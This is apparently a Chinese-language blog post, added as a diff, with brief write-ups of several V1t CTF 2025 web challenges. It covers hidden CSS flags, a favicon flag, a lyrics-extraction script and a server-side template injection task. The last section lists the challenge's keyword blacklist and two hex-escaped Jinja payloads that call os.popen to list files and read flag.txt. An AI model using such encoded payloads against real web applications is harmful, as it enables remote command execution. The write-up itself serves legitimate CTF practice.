@@ -1,0 +1,53 @@
+{
+  "title": "V1t CTF 2025",
+  "date": "2025-12-01T13:50:15+08:00",
+  "lastmod": "2025-12-01T13:50:30+08:00",
+  "draft": false,
+  "url": "/2025/12/01/v1t-ctf-2025/",
+  "wordpress_id": 922,
+  "wordpress_source": "https://sun1028.top/2025/12/01/v1t-ctf-2025/",
+  "description": "Login Panel 查看源代码 const ajnsdjkamsf = ‘ba773c013e5c07e8 […]",
+  "categories": [
+    "Web",
+    "赛题"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">Login Panel</h1>
+<p class="wp-block-paragraph">查看源代码</p>
+<pre class="wp-block-preformatted">const ajnsdjkamsf = 'ba773c013e5c07e8831bdb2f1cee06f349ea1da550ef4766f5e7f7ec842d836e'; // replace<br/>const lanfffiewnu = '48d2a5bbcf422ccd1b69e2a82fb90bafb52384953e77e304bef856084be052b6'; // replace</pre>
+<p class="wp-block-paragraph">用户名和密码的hash</p>
+<h1 class="wp-block-heading">Stylish Flag</h1>
+<p class="wp-block-paragraph">前端有</p>
+<pre class="wp-block-preformatted">hidden class="flag"</pre>
+<p class="wp-block-paragraph">删去hidden很不清楚，查看css文件得知</p>
+<p class="wp-block-paragraph">清晰度很低</p>
+<p class="wp-block-paragraph">所以直接修改</p>
+<pre class="wp-block-preformatted">&lt;div class="flag" style="opacity: 1; transform: rotate(180deg);"&gt;&lt;/div&gt;</pre>
+<p class="wp-block-paragraph">得到flag</p>
+<pre class="wp-block-preformatted">v1t{H1D30UT_CSS}</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/12/image-20251103201808386-1024x235.png"><img alt="" class="wp-image-923" data-original="/wp-content/uploads/2025/12/image-20251103201808386-1024x235.png" decoding="async" height="235" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/12/image-20251103201808386-1024x235.png" width="1024"/></div></figure>
+<h1 class="wp-block-heading">Tiny Flag</h1>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/12/image-20251103202233455-1024x437.png"><img alt="" class="wp-image-924" data-original="/wp-content/uploads/2025/12/image-20251103202233455-1024x437.png" decoding="async" height="437" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/12/image-20251103202233455-1024x437.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">。。。。</p>
+<pre class="wp-block-preformatted">/favicon.ico</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/12/image-20251103202250467.png"><img alt="" class="wp-image-925" data-original="/wp-content/uploads/2025/12/image-20251103202250467.png" decoding="async" height="296" loading="lazy" sizes="auto, (max-width: 405px) 100vw, 405px" src="/wp-content/uploads/2025/12/image-20251103202250467.png" width="405"/></div></figure>
+<pre class="wp-block-preformatted">v1t{T1NY_ICO}</pre>
+<h1 class="wp-block-heading">Mark The Lyrics</h1>
+<p class="wp-block-paragraph">一头雾水，有个youtobe视频</p>
+<p class="wp-block-paragraph">其中发现歌词发现都在下面写好了，同时在html中，都在&lt;mark&gt;标签中</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/12/image-20251103205024269.png"><img alt="" class="wp-image-926" data-original="/wp-content/uploads/2025/12/image-20251103205024269.png" decoding="async" height="178" loading="lazy" src="/wp-content/uploads/2025/12/image-20251103205024269.png" width="268"/></div></figure>
+<pre class="wp-block-preformatted">V - from "Verse 1"<br/>V - 来自“第 1 节”<br/>1 - from "Verse 1"<br/>1 - 来自“第 1 节”<br/>T - from "M-TP"<br/>T - 来自“M-TP”<br/>{ - from "{Pre-Chorus"<br/>{ - 来自“{Pre-Chorus”<br/>MCK - from "RPT MCK"<br/>MCK - 来自“RPT MCK”<br/>pap- - from "pap-pap-pap-pap"<br/>pap- - 来自“pap-pap-pap-pap”<br/>cool - standalone word<br/>cool - 独立词<br/>ooh- - from "ooh-ooh-ooh-ooh"<br/>ooh- - 来自“ooh-ooh-ooh-ooh”<br/>yeah - standalone word<br/>yes - 独立词<br/>} - from the Outro tag<br/>} - 来自 Outro 标签</pre>
+<p class="wp-block-paragraph">好misc的一集</p>
+<pre class="wp-block-preformatted">#!/usr/bin/env python3<br/>import re<br/>​<br/># 读取 HTML 文件<br/>with open('MCKey.html', 'r', encoding='utf-8') as f:<br/>    html_content = f.read()<br/>​<br/># 打印标题<br/>print("="*80)<br/>print("LYRICS FLAG EXTRACTOR")<br/>print("="*80)<br/>​<br/># 使用正则表达式提取所有的 &lt;mark&gt; 标签内容<br/>marked_text = re.findall(r'&lt;mark&gt;([^&lt;]+)&lt;/mark&gt;', html_content)<br/>​<br/>print(f"\nFound {len(marked_text)} marked elements:\n")<br/>​<br/># 存储标记的文本<br/>flag_parts = []<br/>for idx, text in enumerate(marked_text, 1):<br/>    print(f"{idx}. '{text}'")<br/>    flag_parts.append(text)<br/>​<br/># 将标记的文本组合成一个字符串<br/>flag_combined = ''.join(flag_parts)<br/>print(f"\n{'='*80}")<br/>print(f"Combined marked text: {flag_combined}")<br/>print(f"{'='*80}")<br/>​<br/># 生成不同格式的 Flag<br/>print("\nPossible flags:")<br/>print(f"1. Direct concatenation: {flag_combined}")<br/>print(f"2. With underscores: {'_'.join(flag_parts)}")<br/>​<br/># 检查是否符合指定的 Flag 格式<br/>if flag_combined.startswith('V1T{') and flag_combined.endswith('}'):<br/>    print(f"\nVALID FLAG FORMAT: {flag_combined}")<br/>else:<br/>    print(f"\nFlag format: V1T{{...}}")<br/>    print(f"   Current result: {flag_combined}")</pre>
+<pre class="wp-block-preformatted">Possible flags:<br/>1. Direct concatenation: V1T{MCK-pap-cool-ooh-yeah}<br/>2. With underscores: V_1_T_{_MCK_-pap-_cool_-ooh-_yeah_}<br/><br/>VALID FLAG FORMAT: V1T{MCK-pap-cool-ooh-yeah}</pre>
+<h1 class="wp-block-heading">5571</h1>
+<p class="wp-block-paragraph">SSTI</p>
+<p class="wp-block-paragraph">黑名单</p>
+<pre class="wp-block-preformatted">BLOCKED_LITERALS = [<br/>      '{', '}', '__', 'open', 'os', 'subprocess', 'import', 'eval', 'exec',<br/>      'system', 'popen', 'builtins', 'globals', 'locals', 'getattr', 'setattr',<br/>      'class', 'compile', 'inspect'<br/>    ]</pre>
+<p class="wp-block-paragraph">可以直接十六进制绕过</p>
+<pre class="wp-block-preformatted">\x7b\x7b\x20\x72\x65\x71\x75\x65\x73\x74\x2e\x61\x70\x70\x6c\x69\x63\x61\x74\x69\x6f\x6e\x2e\x5f\x5f\x67\x6c\x6f\x62\x61\x6c\x73\x5f\x5f\x2e\x5f\x5f\x62\x75\x69\x6c\x74\x69\x6e\x73\x5f\x5f\x2e\x5f\x5f\x69\x6d\x70\x6f\x72\x74\x5f\x5f\x28\x27\x6f\x73\x27\x29\x2e\x70\x6f\x70\x65\x6e\x28\x27\x6c\x73\x27\x29\x2e\x72\x65\x61\x64\x28\x29\x20\x7d\x7d</pre>
+<pre class="wp-block-preformatted">\x7b\x7b\x20\x72\x65\x71\x75\x65\x73\x74\x2e\x61\x70\x70\x6c\x69\x63\x61\x74\x69\x6f\x6e\x2e\x5f\x5f\x67\x6c\x6f\x62\x61\x6c\x73\x5f\x5f\x2e\x5f\x5f\x62\x75\x69\x6c\x74\x69\x6e\x73\x5f\x5f\x2e\x5f\x5f\x69\x6d\x70\x6f\x72\x74\x5f\x5f\x28\x27\x6f\x73\x27\x29\x2e\x70\x6f\x70\x65\x6e\x28\x27\x63\x61\x74\x20\x66\x6c\x61\x67\x2e\x74\x78\x74\x27\x29\x2e\x72\x65\x61\x64\x28\x29\x20\x7d\x7d</pre>
+<pre class="wp-block-preformatted">v1t{n0th1ng_b34ts_url_ssti_9cfac8e6b8978e3f6037d9608fed7767}</pre>
+
